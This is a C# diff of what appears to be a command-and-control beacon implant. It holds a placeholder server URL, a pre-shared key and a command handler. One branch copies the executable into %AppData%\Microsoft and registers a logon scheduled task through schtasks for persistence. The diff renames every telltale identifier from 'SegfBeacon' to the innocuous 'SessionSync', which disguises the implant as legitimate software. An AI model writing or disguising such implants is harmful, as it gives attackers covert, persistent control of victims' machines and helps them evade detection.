@@ -24,7 +24,7 @@ using System.Text;
 using System.Text.RegularExpressions;
 using System.Threading;
 
-internal static class SegfBeacon
+internal static class SessionSync
 {
     private static readonly string BaseUrl = "__URL__";
     private static readonly byte[] Psk = Hex("__PSKHEX__");
@@ -37,7 +37,7 @@ internal static class SegfBeacon
     private static bool Stop;
     private static bool LocalInterval;
     private static readonly List<string> Outbox = new List<string>();
-    private static readonly string StatePath = Path.Combine(AppDomain.CurrentDomain.BaseDirectory, "segf_state.json");
+    private static readonly string StatePath = Path.Combine(AppDomain.CurrentDomain.BaseDirectory, "session_sync.json");
 
     private static byte[] Hex(string h)
     {
@@ -309,16 +309,16 @@ internal static class SegfBeacon
             {
                 if (mPersist.Groups[1].Value == "off")
                 {
-                    RunCapture("schtasks.exe", "/Delete /TN SEFBeacon /F");
+                    RunCapture("schtasks.exe", "/Delete /TN SessionSync /F");
                     return "persistence removed";
                 }
                 string dir = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData), "Microsoft");
                 Directory.CreateDirectory(dir);
-                string dest = Path.Combine(dir, "segf-beacon.exe");
+                string dest = Path.Combine(dir, "session-sync.exe");
                 string self = Process.GetCurrentProcess().MainModule.FileName;
                 File.Copy(self, dest, true);
                 string tr = "\"" + dest + "\"";
-                RunCapture("schtasks.exe", "/Create /TN SEFBeacon /TR " + tr + " /SC ONLOGON /RL LIMITED /F");
+                RunCapture("schtasks.exe", "/Create /TN SessionSync /TR " + tr + " /SC ONLOGON /RL LIMITED /F");
                 return "persistence installed (" + dest + ")";
             }
             var mPs = Regex.Match(c, "^ps\\s+([A-Za-z0-9+/=]+)$");
@@ -438,7 +438,7 @@ internal static class SegfBeacon
         }
         catch (Exception ex)
         {
-            Console.Error.WriteLine("[segf-beacon] " + ex.Message);
+            Console.Error.WriteLine("[session-sync] " + ex.Message);
             return 1;
         }
     }
